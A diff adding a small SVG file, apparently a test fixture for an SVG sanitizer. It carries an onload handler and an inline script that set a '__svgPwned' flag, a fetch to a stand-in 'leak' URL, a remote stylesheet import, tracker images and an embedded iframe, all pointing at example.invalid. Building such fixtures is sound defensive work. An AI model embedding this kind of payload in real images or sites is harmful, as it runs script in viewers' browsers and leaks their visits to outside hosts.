@@ -1,0 +1,8 @@
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="100" height="100" onload="globalThis.__svgPwned = 1">
+  <style>@import url("https://example.invalid/evil.css"); rect { fill: #00c800; }</style>
+  <script>globalThis.__svgPwned = 2; fetch("https://example.invalid/leak");</script>
+  <rect width="100" height="100"/>
+  <image href="https://example.invalid/tracker.png" width="10" height="10"/>
+  <image xlink:href="http://example.invalid/tracker2.png" x="20" width="10" height="10"/>
+  <foreignObject width="100" height="100"><iframe xmlns="http://www.w3.org/1999/xhtml" src="https://example.invalid/"></iframe></foreignObject>
+</svg>
